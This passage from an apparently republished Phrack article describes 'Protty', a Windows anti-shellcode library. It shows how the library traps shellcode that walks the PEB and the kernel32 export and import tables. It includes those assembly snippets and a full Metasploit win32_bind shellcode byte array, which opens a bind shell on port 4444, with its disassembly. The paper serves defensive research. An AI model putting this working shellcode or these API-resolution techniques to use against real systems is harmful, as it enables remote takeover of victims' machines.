+	AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA 
+
+ 
+As you can see 03h covers "[EBX], EAX/AX/AL". And that's the thing we  
+needed.Now mechanism knows it should scan EAX and EBX registers and update 
+them if their values are "similiar" to address of "DECOYS". Of course the 
+register checking method could be more efficient (should also check more 
+opcodes etc. etc.) - maybe in next versions. 
+
+In the mechanism i have used the table listed above, anyway there is also 
+"another" ("primary") way to determine what registers are used. The way is 
+based on fact that ModR/M byte contains three fields of information (Mod, 
+Reg/Opcode, R/M). By checking bits of those entries we can determine what 
+registers are used by the instruction (surely interesting tables from 
+Intel manuals: "...Addressing Forms with the ModR/M Byte") I'm currently 
+working on disassembler engine, so all those codes related to "opcode  
+decoding" topic should be released in the nearest future. And probably if 
+Protty project will be continued i will exchange the z0mbie dissassembler 
+engine with my own, anyway his baby works very well.  
+
+If you are highly interrested in disassembling the instructions, check the 
+[8]. 
+
+ 
+
+To see how it works, check following example: 
+
+	;----------SNIP--------------------------------------------	 
+	mov   eax,fs:[30h] 
+	mov   eax,[eax+0ch] 
+	mov   esi,[eax+1ch] 	; value changed by protector,ESI=DDDDDDDDh 
+	lodsd			; load one dword <- causes exception		 
+	;----------SNIP-------------------------------------------- 
+
+This example faults on "lodsd" instruction, because application is trying 
+to load 4 bytes from invalid location - ESI  (because it was changed by  
+P2).  
+
+Prevention library takeovers the exception and checks the instruction.  
+This one is "lodsd" so instead of ModR/M byte (because there is no such 
+here) library checks the opcode. When it finds out it is "lodsd"  
+instruction, it scans and updates ESI. Finally the ESI (in this case) is 
+rewritten to 0241F28h (original) and the execution is continued including 
+the "BAD" instruction. 
+
+So that's how P2 works, a lot faster then its older brother P1. 
+
+ 
+--[ VI.   Action - few samples of catched shellcodes 
+
+If you have studied descriptions of all of the mechanisms, it is 
+time to show where/when Protty prevents them. 
+
+Lets take a look at examples of all mechanisms described in paragraph IV. 
+
+PEB (Process Environment Block) parsing 
+--------------------------------------- 
+
+	;----------SNIP-------------------------------------------- 
+	mov eax,dword ptr fs:[30h]	; EAX is now PEB base 
+	mov eax,dword ptr [eax+0ch]	; EAX+0Ch = PEB_LDR_DATA 
+
+	mov esi,dword ptr [eax+1ch]	; get the first entry 
+        ^^^^^^^^^^^^^^^^^^^^^^^^^^^ 
+               | 
+                ---- [P1-I1] 
+
+	mov ebx,[esi+08h]		; EBX=ntdll imagebase 
+	^^^^^^^^^^^^^^^^^ 
+		|	 
+		 ------- [P2-I1] 
+
+	<rest code of PEB parser> 
+	;----------SNIP-------------------------------------------- 
+
+ 
+- Description for P1 
+
+In this example Protty catches the shellcode when the instruction marked 
+as [P1-I1] is executed. Since Protty has protected the PEB_LDR_DATA 
+region (it's marked as PAGE_NOACCESS) all references to it will 
+cause an access violation which will be filtered by Protty. 
+Here, shellcode is trying to get first entry from PEB_LDR_DATA structure, 
+this causes an exception and this way shellcode is catched - attack 
+failed. 
+
+ 
+- Description for P2 
+
+ 
+The mechanism is being activated when [P2-I1] instruction is being 
+executed. ESI value is redirected to invalid location so every 
+reference to it cause an access violation exception, this is 
+filtered by the installed prevention mechanism - in short words: 
+attack failed, shellcode was catched. 
+
+ 
+
+searching for kernel in memory 
+------------------------------ 
+
+I think here code is not needed, anyway when/where protty will act in 
+this case? As you probably remember from paragraph IV the  
+kernel search code works together with SEH (structured exception handler) 
+frame. Everytime shellcode tries invalid location SEH frame handles the 
+exception and the search procedure is continued. When Protty is active 
+shellcode doesn't have any "second chance" - what does it mean? It means 
+that when shellcode will check invalid location (by using SEH) the  
+exception will be filtered by Protty mechanism, in short words shellcode 
+will be catched - attack failed. 
+
+There are also some shellcodes that search the main shellcode in memory 
+also using SEH frames. Generally the idea is to develop small shellcode 
+which will only search for the main one stored somewhere in memory. Since 
+here SEH frames are also used, such type of shellcodes will be also  
+catched. 
+
+ 
+
+export section parsing  
+---------------------- 
+
+We are assuming that the attacker has grabbed the imagebase in unknown 
+way :) (full code in IV-th chapter - i don't want to past it here) 
+
+ 
+	;----------SNIP-------------------------------------------- 
+	; EAX=imagebase of kernel32.dll 
+
+	xor ebp,ebp		      ; zero the counter 
+	mov ebx,[eax+3ch]	      ; get pe header 
+	add ebx,eax		      ; normalize 
+
+	<...snip...> 
+
+	loop_it: 
+	mov edi,[ecx]                 ; get one name 
+	add edi,eax                   ; normalize 
+	cmp dword ptr [edi+4],'Acor'  ; is it GetP-rocA-ddress ?? :) 
+	jne @l                        ; nope -> jump to @l 
+
+	                              ; yes it is 
+	add esi,ebp	              ; add out counter 
+	mov esi,[esi]                 ; get the address 
+        ^^^^^^^^^^^^^ 
+              | 
+               ---[I1] 
+
+	add esi,eax	              ; normalize 
+	int 3	                      ; ESI=address of GetProcAddress 
+
+	@l: 
+	<...snip...> 
+
+	;----------SNIP-------------------------------------------- 
+
+- Description for P1 and P2 
+
+Following example is being catched when [I1] instruction is being 
+executed - when it tries to read the address of GetProcAddress 
+from array with function addresses. Since function addresses array 
+is "protected" all references to it will cause access 
+violation exception, which will be filtered by the mechanism (like in 
+previous points). Shellcode catched, attack failed. 
+
+ 
+import section parsing  
+---------------------- 
+
+ 
+	;----------SNIP-------------------------------------------- 
+	;following example gets LoadLibraryA address from IAT 
+
+	IMAGEBASE 		equ 00400000h  
+
+	mov ebx,IMAGEBASE 
+	mov eax,ebx 
+	add eax,[eax+3ch]                     ; PE header 
+
+	mov edi,[eax+80h]                     ; import RVA 
+	^^^^^^^^^^^^^^^^^ 
+              | 
+               ----[I1] 
+
+	add edi,ebx                           ; normalize 
+	xor ebp,ebp 
+
+	mov edx,[edi+10h]                     ; pointer to addresses 
+        ^^^^^^^^^^^^^^^^^ 
+              | 
+               ----[I2] 
+
+	add edx,ebx                           ; normalize 
+
+	<...snip...> 
+
+	;----------SNIP-------------------------------------------- 
+
+- Description for P1 and P2 
+
+After instruction marked as [I1] is executed, EDI should contain the  
+import section RVA, why should? because since the protection is  
+active import section RVA is faked. In next step (look at instruction 
+[I2]) this will cause access violation exception (because of the fact 
+that FAKED_IAT_RVA + IMAGEBASE = INVALID LOCATION) and the shellcode 
+will be catched. Attack failed also in this case. 
+
+There is also a danger that attacker can hardcode IAT RVA. For such 
+cases import section array of function names is also protected. 
+Look at following code: 
+
+	;----------SNIP-------------------------------------------- 
+
+	<...snip...> 
+
+	@loop: 
+	mov eax,[esi] 
+	^^^^^^^^^^^^^ 
+		| 
+	         --[I1] 
+
+	add eax,ebx 
+	add eax,2 
+	cmp dword ptr [eax],'daoL'            ; is this LoadLibraryA? 
+
+	<...snip...> 
+
+	;----------SNIP-------------------------------------------- 
+
+Instruction [I1] is trying to access memory which is not accessible  
+(protection mechanism changed it) and in the result of 
+this exception is generated. Protty filters the access violation 
+and kills the shellcode - this attack also failed. 
+
+And the last example, some shellcode from metasploit.com: 
+
+ 
+win32_bind by metasploit.com  
+---------------------------- 
+EXITFUNC=seh LPORT=4444 Size=348 Encoder=PexFnstenvSub  
+
+(replace "data" with "data" from protty_example/sample_bo.c then  
+recompile and run) 
+
+unsigned char data[] = 
+"\x31\xc9\x83\xe9\xaf\xd9\xee\xd9\x74\x24\xf4\x5b\x81\x73\x13\x97" 
+"\x25\xaa\xb5\x83\xeb\xfc\xe2\xf4\x6b\x4f\x41\xfa\x7f\xdc\x55\x4a" 
+"\x68\x45\x21\xd9\xb3\x01\x21\xf0\xab\xae\xd6\xb0\xef\x24\x45\x3e" 
+"\xd8\x3d\x21\xea\xb7\x24\x41\x56\xa7\x6c\x21\x81\x1c\x24\x44\x84" 
+"\x57\xbc\x06\x31\x57\x51\xad\x74\x5d\x28\xab\x77\x7c\xd1\x91\xe1" 
+"\xb3\x0d\xdf\x56\x1c\x7a\x8e\xb4\x7c\x43\x21\xb9\xdc\xae\xf5\xa9" 
+"\x96\xce\xa9\x99\x1c\xac\xc6\x91\x8b\x44\x69\x84\x57\x41\x21\xf5" 
+"\xa7\xae\xea\xb9\x1c\x55\xb6\x18\x1c\x65\xa2\xeb\xff\xab\xe4\xbb" 
+"\x7b\x75\x55\x63\xa6\xfe\xcc\xe6\xf1\x4d\x99\x87\xff\x52\xd9\x87" 
+"\xc8\x71\x55\x65\xff\xee\x47\x49\xac\x75\x55\x63\xc8\xac\x4f\xd3" 
+"\x16\xc8\xa2\xb7\xc2\x4f\xa8\x4a\x47\x4d\x73\xbc\x62\x88\xfd\x4a" 
+"\x41\x76\xf9\xe6\xc4\x76\xe9\xe6\xd4\x76\x55\x65\xf1\x4d\xbb\xe9" 
+"\xf1\x76\x23\x54\x02\x4d\x0e\xaf\xe7\xe2\xfd\x4a\x41\x4f\xba\xe4" 
+"\xc2\xda\x7a\xdd\x33\x88\x84\x5c\xc0\xda\x7c\xe6\xc2\xda\x7a\xdd" 
+"\x72\x6c\x2c\xfc\xc0\xda\x7c\xe5\xc3\x71\xff\x4a\x47\xb6\xc2\x52" 
+"\xee\xe3\xd3\xe2\x68\xf3\xff\x4a\x47\x43\xc0\xd1\xf1\x4d\xc9\xd8" 
+"\x1e\xc0\xc0\xe5\xce\x0c\x66\x3c\x70\x4f\xee\x3c\x75\x14\x6a\x46" 
+"\x3d\xdb\xe8\x98\x69\x67\x86\x26\x1a\x5f\x92\x1e\x3c\x8e\xc2\xc7" 
+"\x69\x96\xbc\x4a\xe2\x61\x55\x63\xcc\x72\xf8\xe4\xc6\x74\xc0\xb4" 
+"\xc6\x74\xff\xe4\x68\xf5\xc2\x18\x4e\x20\x64\xe6\x68\xf3\xc0\x4a" 
+"\x68\x12\x55\x65\x1c\x72\x56\x36\x53\x41\x55\x63\xc5\xda\x7a\xdd" 
+"\x67\xaf\xae\xea\xc4\xda\x7c\x4a\x47\x25\xaa\xb5"; 
+
+ 
+Disassembly: 
+
+0012FD68   90               NOP 
+0012FD69   90               NOP 
+0012FD6A   90               NOP 
+0012FD6B   90               NOP 
+0012FD6C   90               NOP 
+0012FD6D   90               NOP 
+0012FD6E   90               NOP 
+0012FD6F   90               NOP 
+0012FD70   90               NOP 
+0012FD71   90               NOP 
+0012FD72   90               NOP 
+0012FD73   31C9             XOR ECX,ECX 
+0012FD75   83E9 AF          SUB ECX,-51 
+0012FD78   D9EE             FLDZ 
+0012FD7A   D97424 F4        FSTENV (28-BYTE) PTR SS:[ESP-C] 
+0012FD7E   5B               POP EBX 
+0012FD7F   8173 13 9725AAB5 XOR DWORD PTR DS:[EBX+13],B5AA2597 
+0012FD86   83EB FC          SUB EBX,-4 
+0012FD89  ^E2 F4            LOOPD SHORT 0012FD7F	; DECODING LOOP 
+
+decoded data: 
+
+0012FD8B   FC               CLD 
+0012FD8C   6A EB            PUSH -15 
+0012FD8E   4F               DEC EDI 
+0012FD8F   E8 F9FFFFFF      CALL 0012FD8D		; [!] 
+0012FD94   60               PUSHAD 
+0012FD95   8B6C24 24        MOV EBP,DWORD PTR SS:[ESP+24] 
+0012FD99   8B45 3C          MOV EAX,DWORD PTR SS:[EBP+3C] 
+0012FD9C   8B7C05 78        MOV EDI,DWORD PTR SS:[EBP+EAX+78] 
+0012FDA0   01EF             ADD EDI,EBP 
+0012FDA2   8B4F 18          MOV ECX,DWORD PTR DS:[EDI+18] 
+0012FDA5   8B5F 20          MOV EBX,DWORD PTR DS:[EDI+20] 
+0012FDA8   01EB             ADD EBX,EBP 
+
+... 
+
+[!] 0012FD8F (calls) -> 0012FD8D (jumps) -> 0012FDDE 
+
+(PARSING PEB BLOCK ROUTINE) 
+0012FDDE   31C0             XOR EAX,EAX 
+0012FDE0   64:8B40 30       MOV EAX,DWORD PTR FS:[EAX+30] 
+0012FDE4   8B40 0C          MOV EAX,DWORD PTR DS:[EAX+C] 
+0012FDE7   8B70 1C          MOV ESI,DWORD PTR DS:[EAX+1C] ; [!!-P1] 
+0012FDEA   AD               LODS DWORD PTR DS:[ESI]	  ; [!!-P2] 
+
+ 
+
+[!!-P1] - protty (P1) takeovers the program execution when instruction 
+          at 0012FDE7h (MOV ESI,DWORD PTR DS:[EAX+1C]) is being 
+          executed, application is terminated, attack failed. 
+
+[!!-P2] - P2 works like above, but the execution is redirected when lodsd 
+	  instruction is executed. 
+
+ 
+
+ 
+--[ VII.  Bad points (what you should know) - TODO 
+
+I have tested Protty2 (P2) with:  
+
+- Microsoft Internet Explorer 
+- Mozilla Firefox  
+- Nullsoft Winamp 
+- Mozilla Thunderbird 
+- Winrar 
+- Putty  
+- Windows Explorer 
+
+and few others applications, it worked fine with 2-5 module protected  
+(the standard is 2 modules NTDLL.DLL and KERNEL32.DLL), with not much  
+bigger CPU usage!  You can define the number of protected modules etc.  
+etc. to make it suitable for your machine/software. The GOOD point is 
+that protected memory region is not requested all the time, generally 
+only on loading new modules (so it don't eat CPU a lot). 
+
+However there probably are applications which will not be working stable 
+with protty. I think decreasion of protection methods can make the  
+mechanism more stable however it will also decrease the security level.  
+
+Anyway it seems to be more stable than XP SP2 :)) I'm preparing for  
+exams so I don't really have much time to spend it on Protty, so while  
+working with it remember this is a kind of POC code. 
+
+ 
+TODO: 
+
+!!! DEFINETLY IMPORTANT !!!  
+
+- add SEH all chain checker  
+
+- code optimization, less code, more *speeeeeed * 
+
+- add vectored exception handling checker 
+
+- add some registry keys/loaders to inject it automatically to  
+  started application 
+
+(if anybody want to play with Protty1): 
+
+- add some align calculation procedure for VirtualProtect, to describe  
+  region size more deeply. 
+
+  Anyway I made SAFE_MEMORY_MODE (new!), here is the description: 
+
+  When protty reaches the point where it checks the memory region 
+  which caused exception, it checks if it's protected. 
+
+  Due to missing of align procedure for (VirtualProtect), Protty region  
+  comparing procedure can be not stable (well rare cases :)) - and 
+  to prevent such cases i made SAFE_MEMORY_MODE. 
+
+  In this case Protty doesn't check if memory which caused exception 
+  is laying somewhere inside protected region table. Instead of this 
+  Protty gets actual protection of this memory address (Im using 
+  VirtualProtect - not the VirtualQuery because it fails on special 
+  areas). Then it checks that actual protection is set to  
+  PAGE_NOACCESS if so, Protty deprotects all protected regions and 
+  checks the protection again, if it was changed it means that  
+  requested memory lays somewhere inside of protected regions. 
+  The rest of mechanism is the same (i think it is even more 
+  better then align procedure, anyway it seems to work well) 
+
+  (you can turn on safe mode via editing the prot/conf.inc and rebuilding 
+  the library) 
+
+ 
+--[ VIII. Last words 
+
+In the end I would like to say there is a lot to do (this is a concept), 
+but I had a nice time coding this little thingie. It is based on pretty  
+new ideas, new technology, new stuffs. This description is short and not  
+well documented, like I said better test it yourself and see the effect.  
+Sorry for my bad english and all the *lang* things. If you got any  
+comments or sth drop me an email. 
+
+Few thanks fliez to (random order): 
+-  K.S.Satish, Artur Byszko, Cezary Piekarski, T, Bart Siedlecki, mcb 
+
+ 
+"some birds werent meant to be caged, their feathers are just too bright."  
+                                    - Stephen King, Shawshank Redemption 
+
+ 
+--[ IX. References 
+
+[1] - VirtualQuery API 
+    - msdn.microsoft.com/library/ en-us/memory/base/virtualquery.asp 
+
+[2] - MEMORY_BASIC_INFORMATION structure 
+    - msdn.microsoft.com/library/en-us/ memory/base/memory_basic_ 
+      information_str.asp 
+
+[3] - IsBadWritePtr API 
+    - msdn.microsoft.com/library/ en-us/memory/base/isbadwriteptr.asp 
+
+[4] - Detours library 
+    - research.microsoft.com/sn/detours/  
+
+[5] - Bypassing 3rd Party Windows Buffer Overflow Protection 
+    - http://www.phrack.org/phrack/62/p62-0x05_Bypassing_Win_ 
+      BufferOverflow_Protection.txt 
+
+[6] - Defeating w2k3 stack protection 
+      http://www.ngssoftware.com/papers/defeating-w2k3-stack-protection. 
+      pdf 
+
+[7] - Gaining important datas from PEB under NT boxes 
+      http://vx.netlux.org/29a/29a-6/29a-6.224 
+
+[8] - IA32 Manuals 
+    - http://developer.intel.com/design/Pentium4/documentation.htm 
+
+[9] - An In-Depth Look into the Win32 Portable Executable File Format  
+      (PART2) 
+    - http://msdn.microsoft.com/msdnmag/issues/02/03/PE2/default.aspx 
+
+[10]- Windows Heap Overflows 
+    - http://opensores.thebunker.net/pub/mirrors/blackhat/presentations/ 
+      win-usa-04/bh-win-04-litchfield/bh-win-04-litchfield.pdf 
+
+[11]- Technological Step Into Win32 Shellcodes 
+    - http://www.astalavista.com//data/w32shellcodes.txt 
+
+[12]- EPO: Entry-Point Obscuring 
+    - http://vx.netlux.org/29a/29a-4/29a-4.223 
+
+ 
+--[ X.  Code 
+
+Library binary and source code attached to paper. Also stored on  
+http://pb.specialised.info . 
+
+ 
+--- START OF BASE64 CHUNK - PROTTY LIBRARY PACKAGE --------------- 
+
+<++> PROTT-PACKAGE.ZIP.BASE64 
+
+==== 
+<--> 
+
+ 
+|=[ EOF ]=---------------------------------------------------------------=| 
+
+
+Share this article
+← previous
+next →
+New to Neperos ? Sign Up for free
+Let's discover also
+Phrack Inc. Volume 08 Issue 52 File 07
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 06
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 05
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 04
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 03
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 02
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 08 Issue 52 File 01
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 07 Issue 51 File 11
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 07 Issue 51 File 12
+Phrack Inc
+@eZine • 7 years ago
+Phrack Inc. Volume 07 Issue 51 File 13
+Phrack Inc
+@eZine • 7 years ago
+Recent Articles
+THE SHIP OF HEAVEN
+Immanuel Velikovsky
+@Samantha • 11 hours ago
+Hygla long weekend
+Hygla
+@Hygla • 11 hours ago
+The segestria and its executioner
+Green Sphere
+@dubert • 12 hours ago
+ON TESTING THE POLAR CONFIGURATION
+Immanuel Velikovsky
+@Samantha • 17 hours ago
+Via Manno anni 80 Cagliari
+Sardegna Ricette e varie
+@AniphaeS • 1 day ago
+THE MYTHICALLY BASED PLANETARY MODEL
+Immanuel Velikovsky
+@Samantha • 1 day ago
+ON MARS AND PESTILENCE
+Immanuel Velikovsky
+@Samantha • 1 day ago
+Hygla Greenwich Market
+Hygla
+@Hygla • 1 day ago
+Hygla Einer
+Hygla
+@Hygla • 1 day ago
+The Wide Window
+books corner
+@bluewillow • 1 day ago
+Recent Comments
+@guest
+17 Dec 2026
+ремонт коробки автомат
+@guest
+17 Dec 2026
+установка розеток, выключателей; Монтаж, ремонт или замена осветительных приборов
+@guest
+16 Dec 2026
+Варианты исполнения дивана Честер:
+@guest
+12 Dec 2026
+新成人网站 提供创新的成人娱乐内容。发现 有保障的色情中心 以获得现代化的体验。
+@guest
+11 Dec 2026
+This post creates a meaningful and positive atmosphere for discussion thanks to its clear wording and relaxed conversational style throughout.
+@SueMe
+6 Dec 2026
+Dali, my favourite painter
+Lost Civilizations (@lostcivilizations)
+6 Dec 2026
+Thank you for creating this amazing channel! I find it surprising that much of the scientific community has been slow to embrace Velikovsky's research. Thanks again!
+@AniphaeS
+4 Dec 2026
+Mi sembra circa 100-150gr
+@Adelaide
+3 Dec 2026
+Bene, Quanto yogurt per una porzione?
+@guest
+2 Dec 2026
+so iis it true the NY courts enable and incite coersion money coming from shadow parts of the goverment? i gave you evidence and a feder goverment building inciting it. what did you find?444
+a Francesco Arca production 2016 - 2026
+Terms of Service - Privacy Policy
